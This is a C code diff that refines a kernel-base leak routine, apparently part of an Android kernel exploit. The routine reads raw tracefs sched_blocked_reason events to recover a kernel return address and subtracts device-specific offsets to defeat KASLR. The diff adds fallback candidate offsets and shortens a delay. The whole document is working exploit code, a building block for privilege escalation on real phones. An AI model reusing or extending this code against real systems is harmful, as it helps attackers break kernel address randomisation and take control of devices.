@@ -12,8 +12,11 @@ static int tracefs_write_str(const char *path, const char *s) {
 int tracefs_leak_kernel_base(uint64_t *out) {
   if (!out) return 0;
   uint32_t event_id_want = (active_offsets && active_offsets->tracefs_event_id) ? active_offsets->tracefs_event_id : 106;
-  /* Exact return address offset inside __schedule (0x010b2ba8 + 0xca0 = 0x010b3848) for F956USQU2CYI7 */
-  uint64_t caller_off = 0x010b3848ULL;
+  
+  /* 优先使用 offsets.h 中配置好的偏移量 (0xdb1a0 对应 worker_thread+0xa0) */
+  uint64_t primary_off = (active_offsets && active_offsets->tracefs_caller_off) ? active_offsets->tracefs_caller_off : 0xdb1a0ULL;
+  uint64_t candidates[] = { primary_off, 0xdb1a0ULL, 0x010b3848ULL };
+  size_t num_candidates = sizeof(candidates) / sizeof(candidates[0]);
 
   if (!tracefs_write_str("/sys/kernel/tracing/tracing_on", "0")) return 0;
   if (!tracefs_write_str("/sys/kernel/tracing/events/sched/sched_blocked_reason/enable", "1")) return 0;
@@ -21,7 +24,7 @@ int tracefs_leak_kernel_base(uint64_t *out) {
   int tfd = open("/sys/kernel/tracing/trace", O_WRONLY | O_TRUNC | O_CLOEXEC);
   if (tfd >= 0) close(tfd);
   system("sync; dd if=/dev/zero of=/data/local/tmp/.t bs=4k count=256 conv=fsync 2>/dev/null; rm -f /data/local/tmp/.t");
-  sleep(1);
+  usleep(200000);
   tracefs_write_str("/sys/kernel/tracing/tracing_on", "0");
 
   int found = 0;
@@ -54,13 +57,20 @@ int tracefs_leak_kernel_base(uint64_t *out) {
             uint16_t event_id = *(uint16_t *)(buf + pay);
             if (event_id == event_id_want) {
               uint64_t caller = *(uint64_t *)(buf + pay + 0x10);
-              uint64_t base = caller - caller_off;
-              if (caller >= 0xffff000000000000ULL && base >= KIMAGE_TEXT_BASE && (base & 0xffff) == 0) {
-                pr_info("tracefs leak: caller=%016llx -> exact base=%016llx\n",
-                        (unsigned long long)caller, (unsigned long long)base);
-                result = base;
-                found = 1;
-                break;
+              if (caller >= 0xffff000000000000ULL) {
+                for (size_t i = 0; i < num_candidates; i++) {
+                  uint64_t base = caller - candidates[i];
+                  if (base >= KIMAGE_TEXT_BASE && (base & 0xffff) == 0) {
+                    pr_info("tracefs leak: caller=%016llx (off=0x%llx) -> exact base=%016llx\n",
+                            (unsigned long long)caller, (unsigned long long)candidates[i], (unsigned long long)base);
+                    result = base;
+                    found = 1;
+                    break;
+                  }
+                }
+                if (!found) {
+                  pr_info("tracefs seen unmatched caller=%016llx\n", (unsigned long long)caller);
+                }
               }
             }
           }
